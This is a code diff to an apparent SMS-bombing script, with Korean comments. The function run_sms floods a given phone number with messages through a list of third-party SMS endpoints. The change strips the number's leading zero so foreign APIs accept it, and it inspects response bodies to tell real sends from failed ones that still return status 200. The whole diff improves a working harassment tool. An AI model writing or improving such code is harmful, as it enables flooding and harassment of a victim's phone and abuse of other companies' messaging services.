@@ -166,15 +166,24 @@ async def run_sms(phone, count):
                 if "headers" in ep:
                     headers.update(ep["headers"])
 
-                if ep.get("method") == "GET":
-                    async with session.get(ep["url"], params=ep["payload"](phone), headers=headers, timeout=5) as r:
-                        status = r.status
-                else:
-                    async with session.post(ep["url"], json=ep["payload"](phone), headers=headers, timeout=5) as r:
-                        status = r.status
+                # 전화번호 앞자리 0 제거 (해외 API들은 82로 시작하는 걸 좋아함)
+                clean_phone = phone[1:] if phone.startswith("0") else phone
 
+                if ep.get("method") == "GET":
+                    async with session.get(ep["url"], params=ep["payload"](clean_phone), headers=headers, timeout=5) as r:
+                        status = r.status
+                        text = await r.text()
+                else:
+                    async with session.post(ep["url"], json=ep["payload"](clean_phone), headers=headers, timeout=5) as r:
+                        status = r.status
+                        text = await r.text()
+
+                # 상태 코드가 200대여도 진짜 에러 메시지가 들어있을 수 있음
                 if status in (200, 201, 202):
-                    logs.append(f"[+] {i+1}/{count} [{ep['name']}] OK (Success)")
+                    if any(err in text.lower() for err in ["error", "invalid", "fail", "not found", "false"]):
+                        logs.append(f"[-] {i+1} [{ep['name']}] Fake OK (내용: {text[:20]}...)")
+                    else:
+                        logs.append(f"[+] {i+1}/{count} [{ep['name']}] 진짜 성공!")
                 else:
                     logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
             except Exception as e:
